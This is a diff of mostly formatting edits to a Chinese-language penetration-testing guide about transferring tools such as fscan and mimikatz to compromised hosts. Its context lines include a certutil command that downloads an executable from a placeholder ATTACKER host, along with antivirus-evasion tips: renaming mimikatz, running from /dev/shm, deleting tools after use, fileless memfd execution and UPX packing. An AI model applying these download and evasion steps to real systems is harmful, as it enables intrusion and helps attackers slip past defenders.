@@ -39,7 +39,7 @@ python3 -m http.server 8888 --directory /pentest/arsenal/fscan/
 在本地通过代理隧道执行工具 vs 把工具传到目标上直接执行，这不是随意选择：
 
 | 因素 | 本地通过隧道执行 | 目标上直接执行 |
-|------|------------------|----------------|
+| ------|------------------|----------------|
 | 网络流量 | 所有扫描流量走隧道，带宽受限 | 流量从目标直接发出，无瓶颈 |
 | ICMP | SOCKS5 不支持 ICMP，存活探测失效 | 正常发 ICMP 包，存活探测正常 |
 | UDP | SOCKS5 通常不支持 UDP | 正常 UDP 通信 |
@@ -173,6 +173,7 @@ scp -o ProxyJump=user@JUMP fscan user@TARGET:/tmp/fscan
 ```cmd
 certutil -urlcache -split -f http://ATTACKER:8888/tool.exe C:\Windows\Temp\tool.exe
 ```
+
 certutil 是证书工具，但可以下载任意文件。杀软可能监控这个命令，但很多环境下仍然有效。
 
 ### 方法 2：PowerShell
@@ -240,14 +241,18 @@ ftp -s:commands.txt
 ## 杀软应对
 
 ### Linux
+
 Linux 服务器很少有 AV/EDR。如果有，考虑：
+
 - 换目录：`/dev/shm/`（内存文件系统，不写磁盘）、`/tmp/`、`/var/tmp/`
 - 重命名：别用原始工具名（fscan → 随机名如 `svc_check`）
 - 执行后立即删除：`./tool args; rm -f tool`
 - memfd 无文件执行（高级）：通过 `/proc/self/fd/` 加载
 
 ### Windows
+
 Windows 下 AV 检测更严格，需要更多技巧：
+
 - **换名字**：`mimikatz.exe` → `svc_diag.exe`
 - **换目录**：`C:\Windows\Temp\`、`C:\ProgramData\`、用户 Temp 目录
 - **UPX 加壳**：`upx -9 tool.exe`，改变文件 hash
